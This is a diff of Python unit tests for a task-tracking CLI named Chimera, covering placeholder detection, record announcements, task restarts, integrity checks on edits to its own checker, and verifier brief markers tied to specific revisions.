                 (root / "chimera.yml").write_text(yml, encoding="utf-8")
             (root / "knowledge/product").mkdir(parents=True, exist_ok=True)
             (root / "knowledge/product/FEAT-001.md").write_text(feat_md, encoding="utf-8")
-            (root / "tasks/TASK-001-t.md").write_text(task_md, encoding="utf-8")
+            (root / "knowledge/tasks/TASK-001-t.md").write_text(task_md, encoding="utf-8")
             st = run_cli("--root", tmp, "start", "TASK-001")
             self.assertEqual(st.returncode, 0, st.stdout + st.stderr)
             self.assertIn('Tell the user: starting TASK-001 "Tracker"', st.stdout)
             self.assertIn("AC-1 (Chrome plays the loop.)", st.stdout)
+            self.assertEqual(run_cli("--root", tmp, "brief", "TASK-001", "--role", "verifier").returncode, 0)
             (root / "src").mkdir()
             (root / "src/app.js").write_text("export const ok = true;\n", encoding="utf-8")
+            run_cli("--root", tmp, "brief", "TASK-001", "--role", "verifier")
             rev = re.search(r"rev ([0-9a-f]{12})", run_cli("--root", tmp, "status", "TASK-001").stdout).group(1)
             return root, rev
 
@@ -2003,6 +2006,7 @@ class Chimera130Tests(unittest.TestCase):
             yml = yml.replace("checks:\n", "checks:\n  app-trial:\n    command: [python3, tests/check_app.py]\n    covers: [\"src/**\", \"tests/**\"]\n", 1)
             yml = yml.replace("always: []", "always: [app-trial]")
             (root / "chimera.yml").write_text(yml, encoding="utf-8")
+            run_cli("--root", tmp, "brief", "TASK-001", "--role", "verifier")
             rev2 = re.search(r"rev ([0-9a-f]{12})", run_cli("--root", tmp, "status", "TASK-001").stdout).group(1)
             ob2 = run_cli("--root", tmp, "observe", "TASK-001", "AC-1", "pass", "Loop played again", "--by", "verifier", "--revision", rev2)
             self.assertEqual(ob2.returncode, 0, ob2.stdout + ob2.stderr)
@@ -2044,7 +2048,7 @@ class Chimera130Tests(unittest.TestCase):
             self.assertEqual(run_cli("--root", tmp, "init", "--kind", "software").returncode, 0)
             (root / "knowledge/product").mkdir(parents=True, exist_ok=True)
             (root / "knowledge/product/FEAT-001.md").write_text(feat_md, encoding="utf-8")
-            (root / "tasks/TASK-001-t.md").write_text(
+            (root / "knowledge/tasks/TASK-001-t.md").write_text(
                 "---\nid: TASK-001\ntype: task\ntitle: Tracker\nsummary: s.\nstatus: ready\nowner: lead\n"
                 "mode: standard\noutcome: o.\nimplements: [FEAT-001]\nowns: [\"src/**\"]\n"
                 "skills: [build/implement]\nacceptance:\n"
@@ -2054,6 +2058,7 @@ class Chimera130Tests(unittest.TestCase):
                 encoding="utf-8",
             )
             self.assertEqual(run_cli("--root", tmp, "start", "TASK-001").returncode, 0)
+            self.assertEqual(run_cli("--root", tmp, "brief", "TASK-001", "--role", "verifier").returncode, 0)
             (root / "src").mkdir()
             (root / "src/app.js").write_text("x\n", encoding="utf-8")
 
@@ -2071,6 +2076,7 @@ class Chimera130Tests(unittest.TestCase):
             self.assertEqual(run_cli("--root", tmp, "observe", "TASK-001", "AC-4", "pass", "Felt right", "--by", "alice").returncode, 0)
 
             # evidence: globs cannot launder code coverage under code_requires_command_check
+            run_cli("--root", tmp, "brief", "TASK-001", "--role", "verifier")
             rev = re.search(r"rev ([0-9a-f]{12})", run_cli("--root", tmp, "status", "TASK-001").stdout).group(1)
             for ac in ("AC-1", "AC-2", "AC-3", "AC-5"):
                 ok = run_cli("--root", tmp, "observe", "TASK-001", ac, "pass", "Verified", "--by", "verifier", "--revision", rev)
@@ -2094,7 +2100,7 @@ class Chimera130Tests(unittest.TestCase):
                 self.assertIn('"evidence/**"', (root / "chimera.yml").read_text(encoding="utf-8"))
                 (root / "knowledge/product").mkdir(parents=True, exist_ok=True)
                 (root / "knowledge/product/FEAT-001.md").write_text(feat_md, encoding="utf-8")
-                (root / "tasks/TASK-001-t.md").write_text(
+                (root / "knowledge/tasks/TASK-001-t.md").write_text(
                     "---\nid: TASK-001\ntype: task\ntitle: T\nsummary: s.\nstatus: ready\nowner: lead\n"
                     "mode: standard\noutcome: o.\nimplements: [FEAT-001]\n" + owns_line
                     + "skills: [build/implement]\nacceptance:\n- id: AC-1\n  source: [FEAT-001]\n  expect: e.\n"
@@ -2102,14 +2108,156 @@ class Chimera130Tests(unittest.TestCase):
                     encoding="utf-8",
                 )
                 self.assertEqual(run_cli("--root", tmp, "start", "TASK-001").returncode, 0)
+                self.assertEqual(run_cli("--root", tmp, "brief", "TASK-001", "--role", "verifier").returncode, 0)
                 (root / "src").mkdir()
                 (root / "src/app.js").write_text("x\n", encoding="utf-8")
+                run_cli("--root", tmp, "brief", "TASK-001", "--role", "verifier")
                 rev = re.search(r"rev ([0-9a-f]{12})", run_cli("--root", tmp, "status", "TASK-001").stdout).group(1)
                 ob = run_cli("--root", tmp, "observe", "TASK-001", "AC-1", "pass", "ok", "--by", "verifier", "--revision", rev)
                 self.assertEqual(ob.returncode, 0, ob.stdout + ob.stderr)
                 fin = run_cli("--root", tmp, "finish", "TASK-001")
                 self.assertEqual(fin.returncode, 1, f"owns={owns_line!r}: {fin.stdout}")
                 self.assertIn("src/app.js", fin.stdout)
+
+    def test_v138_placeholders_announcements_restarts_brief_marker_integrity(self):
+        feat_ok = ("---\nid: FEAT-001\ntype: feature\ntitle: Tracker\nsummary: Perform a loop live.\nstatus: active\n"
+                   "owner: lead\n---\n\n# Feature\n\n## Behavior\nThe player presses play and hears the loop.\n")
+
+        def task(tid, expect="Chrome plays the loop.", extra=""):
+            return (f"---\nid: {tid}\ntype: task\ntitle: Tracker {tid}\nsummary: Build it.\nstatus: ready\nowner: lead\n"
+                    "mode: standard\noutcome: Tracker plays.\nimplements: [FEAT-001]\nowns: [\"src/**\", \"tests/**\"]\n"
+                    "acceptance:\n- id: AC-1\n  source: [FEAT-001]\n"
+                    f"  expect: {expect}\n  method: automated\n  check: trial\n{extra}---\n")
+
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            self.assertEqual(run_cli("--root", tmp, "init", "--kind", "software").returncode, 0)
+            yml = (root / "chimera.yml").read_text(encoding="utf-8").replace(
+                "checks:\n", "checks:\n  trial:\n    command: [python3, tests/trial.py]\n    covers: [\"src/**\", \"tests/**\"]\n", 1)
+            (root / "chimera.yml").write_text(yml, encoding="utf-8")
+            (root / "knowledge/product").mkdir(parents=True, exist_ok=True)
+            feat = root / "knowledge/product/FEAT-001.md"
+
+            # 1. Template text in the feature or the task blocks start
+            feat.write_text(feat_ok.replace("The player presses play and hears the loop.", "Actor, trigger, observable outcome, exceptions."), encoding="utf-8")
+            (root / "knowledge/tasks/TASK-001-t.md").write_text(task("TASK-001"), encoding="utf-8")
+            r = run_cli("--root", tmp, "start", "TASK-001")
+            self.assertEqual(r.returncode, 2, r.stdout + r.stderr)
+            self.assertIn("FEAT-001: still contains template text", r.stderr)
+            feat.write_text(feat_ok, encoding="utf-8")
+            (root / "knowledge/tasks/TASK-001-t.md").write_text(
+                task("TASK-001", expect="The precise expected result, written before implementation."), encoding="utf-8")
+            r = run_cli("--root", tmp, "start", "TASK-001")
+            self.assertEqual(r.returncode, 2)
+            self.assertIn("expect is still template text", r.stderr)
+
+            # 2. start announces governing records once
+            (root / "knowledge/tasks/TASK-001-t.md").write_text(task("TASK-001"), encoding="utf-8")
+            (root / "knowledge/tasks/TASK-002-t.md").write_text(task("TASK-002").replace('owns: ["src/**", "tests/**"]', 'owns: ["lib/**"]'), encoding="utf-8")
+            st1 = run_cli("--root", tmp, "start", "TASK-001")
+            self.assertEqual(st1.returncode, 0, st1.stdout + st1.stderr)
+            self.assertIn("records you haven't been shown yet: FEAT-001", st1.stdout)
+            st2 = run_cli("--root", tmp, "start", "TASK-002")
+            self.assertEqual(st2.returncode, 0, st2.stdout + st2.stderr)
+            self.assertNotIn("haven't been shown", st2.stdout)
+
+            # 3. Late test script note, restart honesty, no skills / chimera.yml noise
+            (root / "src").mkdir()
+            (root / "src/app.js").write_text("x\n", encoding="utf-8")
+            (root / "tests").mkdir()
+            (root / "tests/trial.py").write_text("print('ok')\n", encoding="utf-8")
+            rs = run_cli("--root", tmp, "start", "TASK-001", "--restart", "--reason", "Tighten the criterion")
+            self.assertIn("Tell the user: restarted TASK-001 because Tighten the criterion — what changed:", rs.stdout)
+            fin = run_cli("--root", tmp, "finish", "TASK-001")
+            self.assertEqual(fin.returncode, 0, fin.stdout + fin.stderr)
+            self.assertIn("check script(s) written or changed after start: tests/trial.py", fin.stdout)
+            self.assertIn("restarted 1×", fin.stdout)
+            self.assertIn("didn't see them fail without the change): tests/trial.py", fin.stdout)
+            self.assertNotIn("skills is empty", fin.stdout)
+            self.assertNotIn("governing file changed: chimera.yml", fin.stdout)
+
+            # 4. Editing Chimera's own checker during a task is a gap
+            tool = root / ".chimera/chimera.py"
+            tool.write_text(tool.read_text(encoding="utf-8") + "\n# tweak\n", encoding="utf-8")
+            fin2 = run_cli("--root", tmp, "finish", "TASK-001")
+            self.assertEqual(fin2.returncode, 1, fin2.stdout)
+            self.assertIn("Chimera's checker or skill files changed during this task: .chimera/chimera.py", fin2.stdout)
+
+        # 5. Verifier criteria require a brief marker; stale revisions name the changed files
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            self.assertEqual(run_cli("--root", tmp, "init", "--kind", "software").returncode, 0)
+            (root / "knowledge/product").mkdir(parents=True, exist_ok=True)
+            (root / "knowledge/product/FEAT-001.md").write_text(feat_ok, encoding="utf-8")
+            (root / "knowledge/tasks/TASK-001-t.md").write_text(
+                task("TASK-001").replace("method: automated\n  check: trial\n", "method: manual\n"), encoding="utf-8")
+            self.assertEqual(run_cli("--root", tmp, "start", "TASK-001").returncode, 0)
+            (root / "src").mkdir()
+            (root / "src/app.js").write_text("x\n", encoding="utf-8")
+            rev = re.search(r"rev ([0-9a-f]{12})", run_cli("--root", tmp, "status", "TASK-001").stdout).group(1)
+            no_brief = run_cli("--root", tmp, "observe", "TASK-001", "AC-1", "pass", "ok", "--by", "verifier", "--revision", rev)
+            self.assertEqual(no_brief.returncode, 2)
+            self.assertIn("run `brief TASK-001 --role verifier`", no_brief.stderr)
+            self.assertEqual(run_cli("--root", tmp, "brief", "TASK-001", "--role", "verifier").returncode, 0)
+            (root / "src/app.js").write_text("changed during verification\n", encoding="utf-8")
+            stale = run_cli("--root", tmp, "observe", "TASK-001", "AC-1", "pass", "ok", "--by", "verifier", "--revision", rev)
+            self.assertEqual(stale.returncode, 2)
+            self.assertIn("Changed since the Verifier brief: src/app.js", stale.stderr)
+
+    def test_v138_signoff_fixes_exact_placeholders_robust_announce_restart_and_siblings(self):
+        feat = ("---\nid: FEAT-001\ntype: feature\ntitle: Cache\nsummary: Serve cached data offline.\nstatus: active\n"
+                "owner: lead\n---\n\n# Feature\n\n## Behavior\nReplace with the cached value when the network is down.\n")
+
+        def task(tid, title, owns):
+            return (f"---\nid: {tid}\ntype: task\ntitle: {title}\nsummary: Fix it.\nstatus: ready\nowner: lead\n"
+                    f"mode: standard\noutcome: Works.\nimplements: [FEAT-001]\nowns: [\"{owns}\"]\n"
+                    "acceptance:\n- id: AC-1\n  source: [FEAT-001]\n  expect: Loader closes files.\n  method: manual\n---\n")
+
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            self.assertEqual(run_cli("--root", tmp, "init", "--kind", "software").returncode, 0)
+            (root / "knowledge/product").mkdir(parents=True, exist_ok=True)
+            (root / "knowledge/product/FEAT-001.md").write_text(feat, encoding="utf-8")
+            (root / "knowledge/tasks/TASK-001-a.md").write_text(task("TASK-001", "Replace with-statement leak in loader", "src/**"), encoding="utf-8")
+            (root / "knowledge/tasks/TASK-002-b.md").write_text(task("TASK-002", "Upgrade tooling", ".chimera/**"), encoding="utf-8")
+            # Real content that merely starts like a template line is not a placeholder; corrupt announced.json is ignored
+            (root / ".chimera/local").mkdir(parents=True, exist_ok=True)
+            (root / ".chimera/local/announced.json").write_text("[]", encoding="utf-8")
+            st = run_cli("--root", tmp, "start", "TASK-001", "TASK-002")
+            self.assertEqual(st.returncode, 0, st.stdout + st.stderr)
+            self.assertIn("haven't been shown yet: FEAT-001", st.stdout)
+
+            # A sibling that owns .chimera/** covers a checker edit; the other task gets no integrity gap
+            tool = root / ".chimera/chimera.py"
+            tool.write_text(tool.read_text(encoding="utf-8") + "\n# upgraded\n", encoding="utf-8")
+            fin = run_cli("--root", tmp, "finish", "TASK-001")
+            self.assertNotIn("checker or skill files changed", fin.stdout)
+
+            # Without the sibling, restart is the documented exit after a deliberate upgrade
+            self.assertEqual(run_cli("--root", tmp, "move", "TASK-002", "cancelled").returncode in (0, 1, 2), True)
+            (root / "knowledge/tasks/TASK-002-b.md").unlink()
+            fin2 = run_cli("--root", tmp, "finish", "TASK-001")
+            self.assertIn("checker or skill files changed during this task: .chimera/chimera.py", fin2.stdout)
+            self.assertIn("start --restart TASK-001", fin2.stdout)
+            self.assertEqual(run_cli("--root", tmp, "brief", "TASK-001", "--role", "verifier").returncode, 0)
+            (root / ".chimera/local/announced.json").write_text("{bad", encoding="utf-8")
+            rs = run_cli("--root", tmp, "start", "TASK-001", "--restart", "--reason", "upgraded Chimera")
+            self.assertIn("Tell the user: restarted TASK-001", rs.stdout)
+            self.assertIn("Chimera checker/skill files re-baselined: .chimera/chimera.py", rs.stdout)
+            self.assertEqual(rs.returncode, 0, rs.stdout + rs.stderr)
+            self.assertFalse((root / ".chimera/local/work/TASK-001/verifier-brief.json").exists())
+            fin3 = run_cli("--root", tmp, "finish", "TASK-001")
+            self.assertNotIn("checker or skill files changed", fin3.stdout)
+
+            # The Verifier must test at the revision its brief was generated for
+            self.assertEqual(run_cli("--root", tmp, "brief", "TASK-001", "--role", "verifier").returncode, 0)
+            old = re.search(r"rev ([0-9a-f]{12})", run_cli("--root", tmp, "status", "TASK-001").stdout).group(1)
+            (root / "src").mkdir()
+            (root / "src/loader.py").write_text("x = 1\n", encoding="utf-8")
+            new = re.search(r"rev ([0-9a-f]{12})", run_cli("--root", tmp, "status", "TASK-001").stdout).group(1)
+            r = run_cli("--root", tmp, "observe", "TASK-001", "AC-1", "pass", "ok", "--by", "verifier", "--revision", new)
+            self.assertEqual(r.returncode, 2)
+            self.assertIn(f"brief was generated at rev {old}", r.stderr)
 
 if __name__ == "__main__":
     unittest.main()
